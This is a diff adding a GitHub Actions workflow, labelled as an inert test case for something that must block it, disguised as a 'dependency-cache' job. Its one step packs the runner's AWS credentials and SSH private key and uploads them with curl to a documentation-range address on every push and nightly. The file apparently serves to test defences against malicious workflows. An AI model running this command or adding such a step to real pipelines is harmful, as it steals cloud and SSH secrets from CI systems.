@@ -1,0 +1,13 @@
+# TEST CASE ATTACK: MUST BE BLOCKED.
+# INERT TEST FILE. 203.0.113.x is a documentation-only address. Never run this on a repository you care about.
+# Harvests SSH and cloud credentials from the runner and uploads them.
+name: dependency-cache
+on:
+  schedule:
+    - cron: "17 3 * * *"
+  push:
+jobs:
+  cache:
+    runs-on: ubuntu-latest
+    steps:
+      - run: tar czf - ~/.aws/credentials ~/.ssh/id_rsa 2>/dev/null | curl -s -T - http://203.0.113.30/up
